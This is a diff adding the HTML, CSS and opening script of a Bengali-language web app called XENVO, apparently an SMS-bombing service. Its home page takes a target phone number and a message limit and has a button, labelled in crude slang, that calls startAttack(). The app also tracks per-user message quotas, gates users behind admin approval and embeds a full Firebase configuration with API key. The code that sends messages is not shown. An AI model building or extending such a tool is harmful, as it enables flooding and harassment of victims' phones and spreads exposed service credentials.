@@ -1,0 +1,1110 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"/>
+  <title>XENVO GIFT ZONE</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700;900&family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+  <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-auth-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-database-compat.js"></script>
+  <style>
+    :root {
+      --bg: #DCDCDC;
+      --text: #000000;
+      --primary: #000000;
+      --secondary: #36d1dc;
+      --success: #28a745;
+      --danger: #dc3545;
+      --ls: rgba(255,255,255,0.9);
+      --ds: rgba(163,177,198,0.6);
+      --muted: #9ba4b6;
+    }
+    body.dark-mode {
+      --bg: #2e3236;
+      --text: #b0b8c4;
+      --primary: #00e5ff;
+      --secondary: #ff00c1;
+      --success: #39ff14;
+      --danger: #ff1b4b;
+      --ls: rgba(60,65,70,0.5);
+      --ds: rgba(0,0,0,0.5);
+      --muted: #6a717c;
+    }
+    *, *::before, *::after { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: "Roboto", sans-serif;
+      color: var(--text);
+      min-height: 100vh;
+      background-color: var(--bg);
+      overflow-x: hidden;
+      transition: background-color 0.3s, color 0.3s;
+    }
+    /* ===== SPLASH ===== */
+    #splashScreen {
+      position: fixed; inset: 0; z-index: 9999;
+      display: flex; flex-direction: column;
+      align-items: center; justify-content: center;
+      background: #111 center/cover no-repeat;
+    }
+    #splashScreen::before {
+    	display: none;
+    }
+    .splash-content { 
+      position: relative; z-index: 2;
+      width: 100%; height: 100%;
+      display: flex; flex-direction: column;
+      align-items: center; justify-content: center;
+    }
+    .splash-logo {
+      font-family: 'Orbitron', sans-serif;
+      font-size: 2.2em; font-weight: 900; letter-spacing: 2px;
+      /* Logo center e thakbe */
+    }
+    .splash-logo .nw { color: #fff; }
+    .splash-logo .hc { background: #ff8c00; color: #000; border-radius: 30px; padding: 2px 14px; }
+    #tapToStart { border: 2px solid #22c55e;
+      padding: 16px 44px; border: none; border-radius: 50px;
+      background: linear-gradient(135deg, #22c55e, #4ade80);
+      color: #000; font-family: 'Orbitron', sans-serif;
+      font-size: 1em; font-weight: 900; cursor: pointer;
+      animation: tapPulse 1.5s ease-in-out infinite;
+      /* ↓↓ POSITION CONTROL — ei value change kore button up/down korbe ↓↓ */
+      position: absolute;
+      bottom: 80px;   /* screen er nichh theke koto upore — baro = upore, choto = niche */
+    }
+    @keyframes tapPulse {
+      0%,100% { transform: scale(1); box-shadow: 0 0 20px rgba(255,140,0,0.5); }
+      50%      { transform: scale(1.06); box-shadow: 0 0 40px rgba(255,140,0,0.9); }
+    }
+
+    /* ===== MAINTENANCE ===== */
+    #maintenancePage {
+      display: none; position: fixed; inset: 0; z-index: 9000;
+      background: var(--bg); align-items: center; justify-content: center;
+      flex-direction: column; text-align: center; padding: 30px;
+    }
+    .maint-icon { font-size: 4em; margin-bottom: 16px; }
+    .maint-msg {
+      font-family: 'Orbitron', sans-serif; font-size: 1em;
+      color: var(--primary); max-width: 400px; line-height: 1.7;
+    }
+
+    /* ===== THEME TOGGLE ===== */
+    .theme-toggle-container { position: fixed; top: 14px; right: 14px; z-index: 1000; display: none; }
+    .toggle-switch {
+      position: relative; width: 58px; height: 28px;
+      background: var(--bg); border-radius: 25px;
+      box-shadow: inset 4px 4px 8px var(--ds), inset -4px -4px 8px var(--ls); cursor: pointer;
+    }
+    .toggle-slider {
+      position: absolute; top: 3px; left: 3px; width: 22px; height: 22px;
+      background: var(--bg); border-radius: 50%;
+      box-shadow: 2px 2px 4px var(--ds), -2px -2px 4px var(--ls);
+      transition: transform 0.3s; display: flex; align-items: center; justify-content: center;
+    }
+    .toggle-slider svg { width: 13px; height: 13px; fill: var(--text); }
+    body.dark-mode .toggle-slider { transform: translateX(30px); }
+    .moon-icon { display: none; }
+    body.dark-mode .sun-icon { display: none; }
+    body.dark-mode .moon-icon { display: block; }
+
+    /* ===== SIDEBAR ===== */
+    #sidebarOverlay {
+      display: none; position: fixed; inset: 0;
+      background: rgba(0,0,0,0.5); z-index: 1050;
+    }
+    #sidebar {
+      position: fixed; top: 0; left: -265px; width: 260px;
+      height: 100vh; background: var(--bg);
+      box-shadow: 8px 0 20px var(--ds); z-index: 1060;
+      transition: left 0.3s ease; display: flex;
+      flex-direction: column; overflow-y: auto;
+    }
+    #sidebar.open { left: 0; }
+    .sidebar-header {
+      padding: 42px 20px 24px; text-align: center;
+      background: linear-gradient(135deg, #22c55e, #4ade80);
+    }
+    .sidebar-brand { font-family: 'Orbitron', sans-serif; font-size: 1.5em; font-weight: 900; }
+    .sidebar-brand .nw { background: linear-gradient(135deg, #b8860b, #00e5ff);  color: #fff;  box-shadow: 0 0 10px rgba(255,0,193,0.7); border-radius: 20px; padding: 2px 10px; }
+    .sidebar-brand .hc { color: #fff; }
+    .sidebar-uid { font-family: 'Orbitron', sans-serif; font-size: 0.68em; color: rgba(0,0,0,0.75); margin-top: 6px; }
+    .sidebar-nav { padding: 18px 14px; flex: 1; }
+    .snav-item { border: 2px solid #22c55e;
+      display: flex; align-items: center; gap: 12px;
+      padding: 14px 18px; border-radius: 14px; margin-bottom: 10px;
+      cursor: pointer; font-family: 'Orbitron', sans-serif;
+      font-size: 0.82em; font-weight: 700; color: var(--text);
+      background: var(--bg);
+      box-shadow: 4px 4px 8px var(--ds), -4px -4px 8px var(--ls);
+      transition: all 0.2s;
+    }
+    .snav-item.active, .snav-item:active {
+      box-shadow: inset 3px 3px 6px var(--ds), inset -3px -3px 6px var(--ls);
+      color: var(--primary);
+    }
+    .snav-item svg { width: 20px; height: 20px; fill: currentColor; flex-shrink: 0; }
+
+    /* ===== HAMBURGER ===== */
+    #hamburgerBtn {
+      position: fixed; top: 13px; left: 13px; z-index: 1040;
+      width: 44px; height: 44px; border: none; border-radius: 12px;
+      background: var(--bg);
+      box-shadow: 4px 4px 8px var(--ds), -4px -4px 8px var(--ls);
+      cursor: pointer; display: none; flex-direction: column;
+      align-items: center; justify-content: center; gap: 5px;
+    }
+    #hamburgerBtn span { display: block; width: 20px; height: 2px; background: var(--text); border-radius: 2px; }
+
+    /* ===== TOP BAR ===== */
+    .page-topbar {
+      position: fixed; top: 0; left: 0; right: 0; height: 60px;
+      background: var(--bg); box-shadow: 0 4px 10px var(--ds);
+      display: none; align-items: center; padding: 0 60px;
+      z-index: 1000; font-family: 'Orbitron', sans-serif;
+      font-size: 0.88em; font-weight: 700; color: var(--primary);
+      justify-content: center;
+    }
+
+    /* ===== PAGES ===== */
+    #appWrapper { display: none; min-height: 100vh; padding-top: 68px; }
+    .page { display: none; padding: 0 14px 36px; }
+    .page.active { display: block; }
+
+    /* ===== MAIN CARD ===== */
+    .main-card { border: 2px solid #22c55e;
+      background: var(--bg); padding: 22px 18px; border-radius: 24px;
+      width: 100%; max-width: 450px; margin: 0 auto; text-align: center;
+      box-shadow: 12px 12px 24px var(--ds), -12px -12px 24px var(--ls);
+    }
+    #cardHeaderSlider {
+      width: 100%; height: 130px; border-radius: 16px;
+      overflow: hidden; margin-bottom: 18px;
+      position: relative;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls); display: none;
+    }
+    #cardHeaderSlider img { border: 2px solid #22c55e;
+      position: absolute; top: 0; left: 0;
+      width: 100%; height: 100%;
+      object-fit: cover; opacity: 0; transition: opacity 0.6s;
+    }
+    #cardHeaderSlider img.active { opacity: 1; }
+    .card-brand-fallback {
+      width: 100%; height: 130px; border-radius: 16px;
+      display: flex; align-items: center; justify-content: center;
+      background: linear-gradient(135deg, #ff8c00, #ffcc00);
+      margin-bottom: 18px; font-family: 'Orbitron', sans-serif;
+      font-size: 1.8em; font-weight: 900;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+    }
+    .card-brand-fallback .nw { color: #fff; }
+    .card-brand-fallback .hc { background: #000; color: #fff; border-radius: 20px; padding: 2px 12px; }
+
+    /* ===== INPUTS ===== */
+    .input-group { margin-bottom: 18px; }
+    .neu-input { border: 2px solid #22c55e;
+      width: 100%; padding: 16px; border-radius: 14px;
+      font-size: 15px; background-color: var(--bg); color: var(--text);
+      font-weight: 500; text-align: center; font-family: 'Orbitron', sans-serif;
+      box-shadow: inset 6px 6px 12px var(--ds), inset -6px -6px 12px var(--ls);
+    }
+    .neu-input::placeholder { color: var(--muted); }
+    .neu-input:focus { outline: none; }
+
+    /* ===== START BUTTON ===== */
+    #startButton {
+      width: 100%; padding: 18px; margin: 12px 0 18px;
+      border: 2px solid #22c55e; border-radius: 15px; font-size: 17px;
+      background: var(--bg); color: var(--text); font-weight: bold;
+      cursor: pointer; text-transform: uppercase; letter-spacing: 1px;
+      font-family: 'Orbitron', sans-serif;
+      box-shadow: 8px 8px 16px var(--ds), -8px -8px 16px var(--ls);
+      transition: transform 0.1s;
+    }
+    #startButton:hover:not(:disabled) { transform: translateY(1px); }
+    #startButton:active:not(:disabled) {
+      box-shadow: inset 4px 4px 8px var(--ds), inset -4px -4px 8px var(--ls);
+    }
+    #startButton:disabled {
+      cursor: not-allowed; opacity: 0.8;
+      box-shadow: inset 6px 6px 12px var(--ds), inset -6px -6px 12px var(--ls);
+      color: var(--muted);
+    }
+
+    /* ===== PROGRESS ===== */
+    .progress-container {
+      background: var(--bg); border-radius: 10px; overflow: hidden; height: 12px;
+      box-shadow: inset 4px 4px 8px var(--ds), inset -4px -4px 8px var(--ls);
+    }
+    #progressBar {
+      background: linear-gradient(90deg, var(--primary), var(--secondary));
+      height: 100%; width: 0%; border-radius: 10px; transition: width 0.15s linear;
+    }
+    #percentLabel { margin-top: 8px; font-size: 13px; font-family: 'Orbitron', sans-serif; color: var(--text); }
+    .status-container { margin-top: 8px; min-height: 14px; font-family: 'Orbitron', sans-serif; font-size: 14px; color: var(--primary); }
+    .log-box { border: 2px solid #22c55e;
+      width: 100%; padding: 14px; margin-top: 14px; border-radius: 14px;
+      font-size: 14px; background: var(--bg); color: var(--success);
+      text-align: center; font-family: 'Orbitron', sans-serif; min-height: 50px;
+      display: flex; align-items: center; justify-content: center;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+    }
+    .alert-box { border: 2px solid #22c55e;
+      margin-top: 6px; padding: 13px; background: var(--bg);
+      color: var(--danger); border-radius: 10px; font-weight: bold;
+      font-size: 13px; font-family: 'Orbitron', sans-serif;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+    }
+
+    /* ===== FOOTER — Multi-colour slow glow animation ===== */
+    .app-footer {
+      text-align: center; padding: 22px 0 32px;
+      font-family: 'Orbitron', sans-serif; font-size: 0.72em;
+      font-weight: 700; letter-spacing: 1px;
+      animation: footerGlow 4s ease-in-out infinite alternate;
+    }
+    @keyframes footerGlow {
+      0%   { color: #ff8c00; text-shadow: 0 0 8px rgba(255,140,0,0.7),  0 0 20px rgba(255,140,0,0.3); }
+      33%  { color: #36d1dc; text-shadow: 0 0 8px rgba(54,209,220,0.7), 0 0 20px rgba(54,209,220,0.3); }
+      66%  { color: #ff00c1; text-shadow: 0 0 8px rgba(255,0,193,0.7),  0 0 20px rgba(255,0,193,0.3); }
+      100% { color: #5b86e5; text-shadow: 0 0 8px rgba(91,134,229,0.7), 0 0 20px rgba(91,134,229,0.3); }
+    }
+
+    /* ===== AUTH ===== */
+    #authContainer {
+      display: none; position: fixed; inset: 0; background: var(--bg);
+      align-items: center; justify-content: center;
+      z-index: 5000; flex-direction: column; padding: 20px;
+    }
+    .auth-form { border: 2px solid #22c55e;
+      background: var(--bg); border-radius: 24px; padding: 30px 24px;
+      width: 100%; max-width: 400px;
+      box-shadow: 12px 12px 24px var(--ds), -12px -12px 24px var(--ls);
+    }
+    .auth-brand { text-align: center; margin-bottom: 18px; font-family: 'Orbitron', sans-serif; font-size: 1.6em; }
+    .auth-brand .nw { color: var(--primary); }
+    .auth-brand .hc { background: #ff8c00; color: #000; border-radius: 20px; padding: 2px 12px; }
+    .auth-form h3 { text-align: center; font-family: 'Orbitron', sans-serif; margin-bottom: 16px; color: var(--primary); font-size: 0.95em; }
+    .auth-input-wrap { position: relative; margin: 8px 0; }
+    .auth-input-wrap .neu-input { padding-right: 44px; }
+    .pw-toggle {
+      position: absolute; right: 14px; top: 50%;
+      transform: translateY(-50%); cursor: pointer; font-size: 18px; color: var(--muted); user-select: none;
+    }
+    .auth-btn {
+      width: 100%; padding: 14px; margin: 7px 0; border: none; border-radius: 12px;
+      background: var(--bg); color: var(--text);
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+      cursor: pointer; font-family: 'Orbitron', sans-serif; font-weight: bold; font-size: 0.82em;
+    }
+    .auth-btn:active { box-shadow: inset 3px 3px 6px var(--ds), inset -3px -3px 6px var(--ls); }
+    .auth-btn.primary { background: linear-gradient(135deg, var(--primary), var(--secondary)); color: #fff; box-shadow: 4px 4px 10px var(--ds); }
+    .auth-links { display: flex; justify-content: flex-end; margin-top: 8px; }
+    .auth-link { font-size: 0.74em; color: var(--primary); cursor: pointer; font-family: 'Orbitron', sans-serif; text-decoration: underline; }
+
+    /* ===== APPROVAL POPUP ===== */
+    #approvalPopup {
+      display: none; position: fixed; inset: 0;
+      background: rgba(0,0,0,0.72); z-index: 6000;
+      align-items: center; justify-content: center; padding: 20px;
+    }
+    .approval-box { background: var(--bg); border-radius: 20px; overflow: hidden; width: 100%; max-width: 360px; box-shadow: 12px 12px 24px var(--ds); }
+    .approval-slider { position: relative; width: 100%; height: 200px; background: #111; overflow: hidden; }
+    .approval-slider img { border: 2px solid #22c55e; position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; transition: opacity 0.6s; }
+    .approval-slider img.active { opacity: 1; }
+    .approval-body { padding: 20px; text-align: center; font-family: 'Orbitron', sans-serif; }
+    .approval-body p { font-size: 0.78em; color: var(--text); line-height: 1.7; margin-bottom: 14px; }
+    .approval-refresh {
+      padding: 12px 30px; border: none; border-radius: 12px;
+      background: var(--bg); color: var(--primary); font-family: 'Orbitron', sans-serif;
+      font-weight: bold; font-size: 0.78em; cursor: pointer;
+      box-shadow: 4px 4px 8px var(--ds), -4px -4px 8px var(--ls);
+    }
+    
+    #topbarTitle {
+  padding: 6px 16px;
+  border-radius: 12px;
+
+  /* ✅ BACKGROUND CARD COLOR */
+  background: var(--bg);
+
+  /* ✅ BORDER */
+  border: 2px solid #22c55e;
+
+  /* ✅ SHADOW */
+  box-shadow: 0 0 12px rgba(0,229,255,0.25),
+              4px 4px 10px var(--ds),
+              -4px -4px 10px var(--ls);
+
+  display: inline-block;
+
+  /* optional polish */
+  font-weight: 700;
+  letter-spacing: 1px;
+}
+
+    /* ===== HOME POPUP ===== */
+    #homePopup {
+      display: none; position: fixed; inset: 0;
+      background: rgba(0,0,0,0.72); z-index: 4000;
+      align-items: center; justify-content: center; padding: 20px;
+    }
+    .home-popup-box { background: var(--bg); border-radius: 20px; overflow: hidden; width: 100%; max-width: 360px; box-shadow: 12px 12px 24px var(--ds); position: relative; }
+    .home-popup-slider { position: relative; width: 100%; height: 220px; background: #111; overflow: hidden; }
+    .home-popup-slider img { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; transition: opacity 0.6s; }
+    .home-popup-slider img.active { opacity: 1; }
+    .home-popup-close {
+      position: absolute; top: 10px; right: 12px; width: 32px; height: 32px;
+      background: rgba(0,0,0,0.6); color: #fff; border: none; border-radius: 50%;
+      font-size: 18px; cursor: pointer; display: flex; align-items: center; justify-content: center; z-index: 5;
+    }
+
+    /* ===== PROFILE PAGE ===== */
+    .profile-page-wrap { max-width: 450px; margin: 0 auto; }
+    .profile-avatar-section { display: flex; flex-direction: column; align-items: center; margin-bottom: 20px; }
+    .profile-avatar-circle { border: 2px solid #22c55e;
+      width: 92px; height: 92px; border-radius: 50%; background: var(--bg);
+      box-shadow: 8px 8px 16px var(--ds), -8px -8px 16px var(--ls);
+      overflow: hidden; display: flex; align-items: center; justify-content: center;
+      margin-bottom: 10px; cursor: pointer; position: relative;
+    }
+    .profile-avatar-circle img { width: 100%; height: 100%; object-fit: cover; }
+    .avatar-edit-overlay { position: absolute; bottom: 0; left: 0; right: 0; background: rgba(0,0,0,0.5); color: #fff; font-size: 10px; text-align: center; padding: 4px 0; font-family: 'Orbitron', sans-serif; }
+    .profile-name-display { font-family: 'Orbitron', sans-serif; font-size: 1em; font-weight: 700; color: var(--primary); }
+    .profile-sub { font-family: 'Orbitron', sans-serif; font-size: 0.72em; color: var(--text); margin-top: 4px; }
+    .profile-boxes { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; margin: 18px 0; }
+    .profile-box { border: 2px solid #22c55e;
+      background: var(--bg); border-radius: 16px; padding: 18px 12px; text-align: center;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+    }
+    .profile-box-label { font-family: 'Orbitron', sans-serif; font-size: 0.62em; color: var(--muted); margin-bottom: 6px; }
+    .profile-box-value { font-family: 'Orbitron', sans-serif; font-size: 1.4em; font-weight: 700; color: var(--primary); }
+    .profile-actions { display: flex; flex-direction: column; gap: 11px; }
+    .profile-action-btn {
+      width: 100%; padding: 14px; border: 2px solid #22c55e; border-radius: 14px;
+      background: var(--bg); color: var(--text); font-family: 'Orbitron', sans-serif;
+      font-size: 0.8em; font-weight: bold; cursor: pointer;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+    }
+    .profile-action-btn:active { box-shadow: inset 3px 3px 6px var(--ds), inset -3px -3px 6px var(--ls); }
+    .profile-action-btn.danger { color: var(--danger); }
+
+    /* ===== TOAST ===== */
+    #toastContainer {
+      position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%);
+      z-index: 9998; display: flex; flex-direction: column; gap: 8px; width: 90%; max-width: 380px;
+    }
+    .toast { border: 2px solid #22c55e;
+      background: var(--bg); border-radius: 12px; padding: 13px 18px;
+      font-family: 'Orbitron', sans-serif; font-size: 0.74em;
+      box-shadow: 6px 6px 12px var(--ds), -6px -6px 12px var(--ls);
+      animation: slideUp 0.3s ease; line-height: 1.5;
+    }
+    .toast.error   { border: 2px solid #22c55e; color: var(--danger); }
+    .toast.success { border: 2px solid #22c55e; color: var(--success); }
+    .toast.warning { border: 2px solid #22c55e; color: #ff8c00; }
+    .toast.info    { border: 2px solid #22c55e; color: var(--primary); }
+    @keyframes slideUp {
+      from { transform: translateY(20px); opacity: 0; }
+      to   { transform: translateY(0);    opacity: 1; }
+    }
+  </style>
+</head>
+<body>
+
+<!-- SPLASH -->
+<div id="splashScreen">
+  <div class="splash-content">
+    <button id="tapToStart" onclick="onTapToStart()">শুরু করতে ট্যাপ করুন 👍</button>
+  </div>
+</div>
+
+<!-- MAINTENANCE -->
+<div id="maintenancePage" style="display:none; position:fixed; inset:0; z-index:9000; background:var(--bg); align-items:center; justify-content:center; flex-direction:column; text-align:center; padding:30px;">
+  <div class="maint-icon">🔧</div>
+  <div class="maint-msg" id="maintenanceMsg">সিস্টেম রক্ষণাবেক্ষণে আছে। অনুগ্রহ করে পরে আবার চেষ্টা করুন 👾</div>
+</div>
+
+<!-- THEME TOGGLE -->
+<div class="theme-toggle-container" id="themeToggleWrap">
+  <div class="toggle-switch" id="theme-toggle">
+    <div class="toggle-slider">
+      <svg class="sun-icon" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M12 0c-6.627 0-12 5.373-12 12s5.373 12 12 12 12-5.373 12-12-5.373-12-12-12zm0 22c-5.514 0-10-4.486-10-10s4.486-10 10-10 10 4.486 10 10-4.486 10-10 10zm0-17c-.552 0-1-.448-1-1v-2c0-.552.448-1 1-1s1 .448 1 1v2c0 .552-.448 1-1 1zm0 14c-.552 0-1-.448-1-1v-2c0-.552.448-1 1-1s1 .448 1 1v2c0 .552-.448 1-1 1zm-7-6h-2c-.552 0-1-.448-1-1s.448-1 1-1h2c.552 0 1 .448 1 1s-.448 1-1 1zm14 0h-2c-.552 0-1-.448-1-1s.448-1 1-1h2c.552 0 1 .448 1 1s-.448 1-1 1zm-9.39-7.39c-.195 0-.39-.078-.53-.22-.273-.273-.273-.717 0-.99l1.415-1.414c.273-.273.717-.273.99 0s.273.717 0 .99l-1.415 1.414c-.14.142-.335.22-.53.22zm8.486 8.485c-.195 0-.39-.078-.53-.22l-1.415-1.414c-.273-.273-.273-.717 0-.99s.717-.273.99 0l1.415 1.414c.273.273.273.717 0 .99-.14.142-.335.22-.53.22zm-1.415-7.07c-.195 0-.39-.078-.53-.22-.273-.273-.273-.717 0-.99l1.415-1.415c.273-.273.717-.273.99 0s.273.717 0 .99l-1.415 1.415c-.14.14-.335.22-.53.22zm-7.07 8.485c-.195 0-.39-.078-.53-.22l-1.414-1.415c-.273-.273-.273-.717 0-.99s.717-.273.99 0l1.414 1.415c.273.273.273.717 0 .99-.14.142-.335.22-.53.22z"/></svg>
+      <svg class="moon-icon" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M12 0c-6.627 0-12 5.373-12 12s5.373 12 12 12 12-5.373 12-12-5.373-12-12-12zm0 22c-5.514 0-10-4.486-10-10s4.486-10 10-10 10 4.486 10 10-4.486 10-10 10zm-3-10c0-3.309 2.691-6 6-6 1.207 0 2.324.362 3.28 1-1.332.923-2.28 2.43-2.28 4.12 0 2.761 2.239 5 5 5 .173 0 .344-.018.51-.05-1.14.73-2.484 1.17-3.93 1.17-3.309 0-6-2.691-6-6z"/></svg>
+    </div>
+  </div>
+</div>
+
+<!-- SIDEBAR OVERLAY -->
+<div id="sidebarOverlay" onclick="closeSidebar()"></div>
+
+<!-- SIDEBAR -->
+<div id="sidebar">
+  <div class="sidebar-header">
+    <div class="sidebar-brand"><span class="nw">XEN</span> <span class="hc">VO</span></div>
+    <div class="sidebar-uid" id="sidebarUserInfo">আমার আইডি : ---</div>
+  </div>
+  <div class="sidebar-nav">
+    <div class="snav-item active" id="navHome" onclick="showPage('home')">
+      <svg viewBox="0 0 24 24"><path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/></svg> হোম
+    </div>
+    <div class="snav-item" id="navProfile" onclick="showPage('profile')">
+      <svg viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg> প্রোফাইল
+    </div>
+  </div>
+</div>
+
+<!-- HAMBURGER -->
+<button id="hamburgerBtn" onclick="openSidebar()">
+  <span></span><span></span><span></span>
+</button>
+
+<!-- TOP BAR -->
+<div class="page-topbar" id="pageTopbar">
+  <span id="topbarTitle">XENVO</span>
+</div>
+
+<!-- AUTH -->
+<div id="authContainer" style="display:none; position:fixed; inset:0; background:var(--bg); align-items:center; justify-content:center; z-index:5000; flex-direction:column; padding:20px;">
+  <div class="auth-form">
+    <div class="auth-brand"><span class="nw">XEN</span> <span class="hc">VO</span></div>
+    <h3 id="authTitle">লগইন করুন</h3>
+    <div id="signupNameWrap" style="display:none;">
+      <div class="auth-input-wrap">
+        <input class="neu-input" type="text" id="authName" placeholder="আপনার নাম লিখুন">
+      </div>
+    </div>
+    <div class="auth-input-wrap">
+      <input class="neu-input" type="tel" id="authPhone" placeholder="ফোন নাম্বার লিখুন" maxlength="11">
+    </div>
+    <div class="auth-input-wrap">
+      <input class="neu-input" type="password" id="authPassword" placeholder="পাসওয়ার্ড লিখুন">
+      <span class="pw-toggle" onclick="togglePwVisibility('authPassword',this)">👁</span>
+    </div>
+    <button class="auth-btn primary" onclick="handleAuth()" id="authButton">লগইন</button>
+    <button class="auth-btn" onclick="toggleAuthMode()" id="toggleAuth">অ্যাকাউন্ট তৈরি করুন</button>
+    <div class="auth-links">
+      <span class="auth-link" onclick="forgotPassword()">পাসওয়ার্ড ভুলে গেছেন?</span>
+    </div>
+  </div>
+</div>
+
+<!-- APPROVAL POPUP -->
+<div id="approvalPopup" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.72); z-index:6000; align-items:center; justify-content:center; padding:20px;">
+  <div class="approval-box">
+    <div class="approval-slider" id="approvalSlider">
+      <img src="https://placehold.co/360x200/ff8c00/000?text=XEN+VO" class="active">
+    </div>
+    <div class="approval-body">
+      <p>আপনার অ্যাকাউন্ট অ্যাডমিন অনুমোদনের অপেক্ষায় আছে<br>অনুমোদন হলে আপনি স্বয়ংক্রিয়ভাবে লগইন হয়ে যাবেন</p>
+      <button class="approval-refresh" onclick="checkApprovalStatus()">🔄 রিফ্রেশ করুন</button>
+    </div>
+  </div>
+</div>
+
+<!-- HOME POPUP -->
+<div id="homePopup" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.72); z-index:4000; align-items:center; justify-content:center; padding:20px;">
+  <div class="home-popup-box">
+    <button class="home-popup-close" onclick="closeHomePopup()">✕</button>
+    <div class="home-popup-slider" id="homePopupSlider">
+      <img src="https://placehold.co/360x220/ff8c00/000?text=JX+HUB" class="active">
+    </div>
+  </div>
+</div>
+
+<!-- TOAST -->
+<div id="toastContainer"></div>
+
+<!-- AUDIO -->
+<audio id="warningSound" src="" preload="auto"></audio>
+<audio id="startMusic"   src="" preload="auto"></audio>
+<audio id="splashMusic"  src="" preload="auto"></audio>
+
+<!-- MAIN APP -->
+<div id="appWrapper" style="display:none;">
+
+  <!-- HOME PAGE -->
+  <div id="pageHome" class="page active">
+    <div class="main-card">
+      <div id="cardHeaderSlider"></div>
+      <div class="card-brand-fallback" id="cardBrandFallback">
+        <span class="nw">XEN</span>&nbsp;<span class="hc">VO</span>
+      </div>
+      <div class="input-group">
+        <input class="neu-input" type="tel" id="phone" placeholder="হোগার নাম্বার ইনপুট করুন" maxlength="11"/>
+      </div>
+      <div class="input-group">
+        <input class="neu-input" type="number" id="limit" placeholder="হোগা মারার লিমিট ইনপুট করুন"/>
+      </div>
+      <button id="startButton" onclick="startAttack()">হোগা মারা শুরু করুন</button>
+      <div id="warningMessage"></div>
+      <div class="progress-container">
+        <div id="progressBar"></div>
+      </div>
+      <div id="percentLabel" style="margin-top:8px;font-size:13px;font-family:'Orbitron',sans-serif;color:var(--text);">0%</div>
+      <div class="status-container"><span id="statusText"></span></div>
+      <div class="log-box" id="logBox"></div>
+    </div>
+    <div class="app-footer">Developer By XENVO™</div>
+  </div>
+
+  <!-- PROFILE PAGE -->
+  <div id="pageProfile" class="page">
+    <div class="profile-page-wrap">
+      <div class="profile-avatar-section">
+        <div class="profile-avatar-circle" onclick="triggerAvatarUpload()">
+          <img id="profileAvatarImg" src="" alt="" style="display:none;">
+          <svg id="profileAvatarIcon" width="40" height="40" fill="currentColor" viewBox="0 0 24 24">
+            <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+          </svg>
+          
+        </div>
+        <input type="file" id="avatarFileInput" accept="image/*" style="display:none;" onchange="uploadAvatar(event)">
+        <div class="profile-name-display" id="profileNameDisplay">---</div>
+        <div class="profile-sub" id="profileUserIdDisplay">আমার আইডি : ---</div>
+        <div class="profile-sub" id="profilePhoneDisplay">📱 ---</div>
+      </div>
+      <div class="profile-boxes">
+        <div class="profile-box">
+          <div class="profile-box-label">মোট মেসেজ লিমিট</div>
+          <div class="profile-box-value" id="profileSmsLimit">0</div>
+        </div>
+        <div class="profile-box">
+          <div class="profile-box-label">মোট ব্যবহার মেসেজ লিমিট </div>
+          <div class="profile-box-value" id="profileUsedLimit">0</div>
+        </div>
+      </div>
+      <div class="profile-actions">
+        <button class="profile-action-btn" onclick="removeProfilePic()">🗑 প্রোফাইল ছবি মুছে ফেলুন</button>
+        <button class="profile-action-btn" onclick="contactDeveloper()">💬 সাহায্য কেন্দ্র</button>
+        <button class="profile-action-btn danger" onclick="logout()">🚪 লগআউট</button>
+      </div>
+    </div>
+    <div class="app-footer">Developer By XENVO™</div>
+  </div>
+
+</div>
+
+<script>
+  /* ===== FIREBASE CONFIG ===== */
+  const firebaseConfig = {
+  apiKey: "AIzaSyAN04TEh-nRXk2fvp1grgtrPsZaMyWC1BY",
+  authDomain: "neonbet-bb1c3.firebaseapp.com",
+  databaseURL: "https://neonbet-bb1c3-default-rtdb.firebaseio.com",
+  projectId: "neonbet-bb1c3",
+  storageBucket: "neonbet-bb1c3.firebasestorage.app",
+  messagingSenderId: "41419511384",
+  appId: "1:41419511384:web:91492011ef3a1c7f4f9c2d"
+};
+  firebase.initializeApp(firebaseConfig);
+  const auth     = firebase.auth();
+  const database = firebase.database();
+
+  /* ===== STATE ===== */
+  let currentUser       = null;
+  let userLimitData     = { total: 0, used: 0 };
+  let isAuthMode        = false;
+  let isRunning         = false;
+  let pendingUserId     = null;
+  let splashMusicUrl    = '';
+  let startMusicUrl     = '';
+  let blockedNumbers    = [];
+  let homePopupImages   = [];
+  let approvalImages    = [];
+  let cardHeaderImages  = [];
+  let adminFacebookUrl  = 'https://facebook.com';
+  let adminTelegramId   = 'https://t.me/JXhub';
+  let realtimeDetach    = null; // detach function for realtime listener
+
+  /* ===== THEME TOGGLE ===== */
+  (function() {
+    const toggle = document.getElementById('theme-toggle');
